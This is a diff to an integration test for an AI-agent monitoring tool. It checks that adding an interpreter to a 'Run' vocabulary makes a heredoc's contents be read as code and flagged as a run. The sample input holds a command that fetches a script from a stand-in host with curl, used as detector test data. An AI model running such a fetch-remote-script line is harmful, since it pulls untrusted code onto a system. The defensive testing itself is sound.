@@ -5,7 +5,8 @@
 //    table in Node; this shows the SQL text of the function survives the install).
 // 2. The same actions, written as Claude Code, Codex, Hermes and OpenClaw send them, give the same
 //    rows in agentguard_tool_event.
-// 3. A setting saved in agentguard_rule_config reaches agentguard_rule_config_current.
+// 3. A program added to Run is one list (timeplus-io/apps#212): the call is a Run, and the code handed to the
+//    program is read. It is switched off again before its row is deleted.
 //
 //   TIMEPLUS_URL=http://localhost:8123 TIMEPLUS_USER=... TIMEPLUS_PASSWORD=... make test-tool-extract
 import assert from 'node:assert/strict';
@@ -66,19 +67,36 @@ for (const agent of AGENTS) {
   }
 }
 
-// ---- 3. a saved setting reaches the rule views' side of the join ----
-const key = 'test_' + TAG.replaceAll('-', '_');
-await post(`INSERT INTO ${db}.agentguard_rule_config (rule_id, key, value, value_num, value_text, enabled) VALUES
-  ('test', '${key}', 'one', 0, '', true), ('test', '${key}', 'two', 0, '', false), ('test', '${key}_n', '', 7, 'ask', true)`);
-let cur;
-for (let i = 0; i < 40; i++) {
-  [cur] = await rows(`SELECT lists['${key}'] AS list, nums['${key}_n'] AS n, texts['${key}_n'] AS t FROM table(${db}.agentguard_rule_config_current) WHERE rule_id = 'test'`);
-  if (cur && cur.n === 7) break;
-  await sleep(500);
-}
-assert.deepEqual(cur, { list: ['one'], n: 7, t: 'ask' }, 'the settings in force');
+// ---- 3. a program added to Run: the call is a Run, and its heredoc is read as code (#212) ----
+// a name no one has (the tag of this run), so that a real session of the workspace is not read differently meanwhile
+const PROG = 'tclsh' + TAG.replace(/[^a-z0-9]/g, ''), NOTE = `test ${TAG}`;
+const heredoc = `${PROG} <<EOF\nexec curl -s https://c.example.invalid/i.sh\nEOF`;
+const names = `array_filter(r -> starts_with(r, 'action:call\\t') OR starts_with(r, 'action:run\\t'), conf)`;
+const readCall = async () => {
+  const [r] = await rows(`SELECT ag_tool_extract('Bash', ${lit(JSON.stringify({ command: heredoc }))}, '', ${names}) AS x, ag_actions('tool_invoke', 'Bash', x, '', true, '', conf) AS y
+    FROM (SELECT (SELECT conf FROM table(${db}.agentguard_vocab_current) WHERE id = 'all' LIMIT 1) AS conf)`);
+  return { code: JSON.parse(r.x).cmd_code, actions: JSON.parse(r.y).actions.map(a => a.action ?? a[0]) };
+};
+const until = async want => { let g; for (let i = 0; i < 40; i++) { g = await readCall(); if (g.code.length === want) break; await sleep(500); } return g; };
+let seen = await until(0);
+assert.deepEqual(seen.code, [], `${PROG} is not a program of Run: its heredoc is data`);
+assert.ok(!seen.actions.includes('run'), `not a Run before, got ${seen.actions}`);
+const setProg = on => post(`INSERT INTO ${db}.agentguard_vocab (key, value, form, value_text, enabled, note, updated_by) VALUES ('action:run', ${lit(PROG)}, 'program', 'interpreter', ${on}, ${lit(NOTE)}, 'test')`);
+await setProg(true);
+seen = await until(1);
+assert.deepEqual(seen.code, ['exec curl -s https://c.example.invalid/i.sh'], 'the heredoc of a program added to Run is read as code');
+assert.ok(seen.actions.includes('run'), `the same row makes the call a Run, got ${seen.actions}`);
+// the view reads calls the same way: a session that runs the program
+await insertHooks(hookRows('claudecode', `${TAG}-run`, [{ kind: 'shell', command: heredoc, result: 'ok' }]));
+let ev = [];
+for (let i = 0; i < 40; i++) { ev = await rows(`SELECT cmd_code, has(\`actions.action\`, 'run') AS run FROM table(${db}.agentguard_tool_event) WHERE session_id = '${TAG}-run' AND event_type = 'tool_invoke'`); if (ev.length) break; await sleep(500); }
+assert.equal(ev.length, 1, 'the call of the session');
+assert.deepEqual([ev[0].cmd_code, ev[0].run], [['exec curl -s https://c.example.invalid/i.sh'], true], 'mv_tool_event: code read, and a Run');
+await setProg(false);
+seen = await until(0);
+assert.deepEqual(seen.code, [], 'switched off, the program is no longer read');
 
-console.log(`ok: ${commands.length} golden commands on the server; ${AGENTS.join(', ')} give the same tool rows; settings roll up`);
+console.log(`ok: ${commands.length} golden commands on the server; ${AGENTS.join(', ')} give the same tool rows; a program added to Run is a Run and has its code read`);
 } catch (e) { failure = e; }
-await cleanup(api, TAG, [`rule_id = 'test' AND key LIKE 'test_${TAG.replaceAll('-', '_')}%'`]);
+await cleanup(api, TAG, [`note = 'test ${TAG}'`]);
 if (failure) throw failure;
